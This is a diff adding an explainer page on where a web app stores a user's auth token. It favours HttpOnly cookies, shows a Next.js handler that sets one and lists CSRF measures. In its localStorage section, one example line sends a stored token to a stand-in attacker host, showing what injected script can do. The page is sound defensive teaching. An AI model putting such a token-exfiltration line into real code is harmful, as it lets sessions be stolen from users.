@@ -1,0 +1,49 @@
+---
+title: Where to store the user token?
+summary: >-
+  Prefer an HttpOnly, Secure, SameSite cookie. JavaScript cannot read it, so an
+  XSS bug cannot steal the token. localStorage is readable by any script on the
+  page.
+seniorInsight: >-
+  Cookies need CSRF protection and extra CORS setup for cross-domain APIs.
+  Whatever you choose, add CSP and sanitize input to prevent XSS, and agree on
+  it with the backend team.
+followUps: []
+---
+
+Prefer an HttpOnly, Secure, SameSite cookie. JavaScript cannot read it, so an XSS bug cannot steal the token. localStorage is readable by any script on the page.
+
+<InteractiveDiagram file="main.diagram.json" />
+
+## Server sets the cookie (Next.js route handler)
+
+```tsx
+import { cookies } from 'next/headers';
+
+export async function POST(req) {
+  const { token } = await login(await req.json());
+  (await cookies()).set('session', token, {
+    httpOnly: true,
+    secure: true,
+    sameSite: 'lax',
+    maxAge: 60 * 60 * 24 * 7,
+    path: '/',
+  });
+  return Response.json({ ok: true });
+}
+```
+
+## Why localStorage is risky
+
+```tsx
+// Any injected script can do this with localStorage:
+fetch('https://evil.example/steal?t=' + localStorage.getItem('token'));
+
+// With an HttpOnly cookie, document.cookie does not expose it.
+```
+
+## Recommended setup
+
+- Short-lived access token kept in memory.
+- Refresh token in an HttpOnly cookie with rotation.
+- SameSite=Lax/Strict or a CSRF token against CSRF.
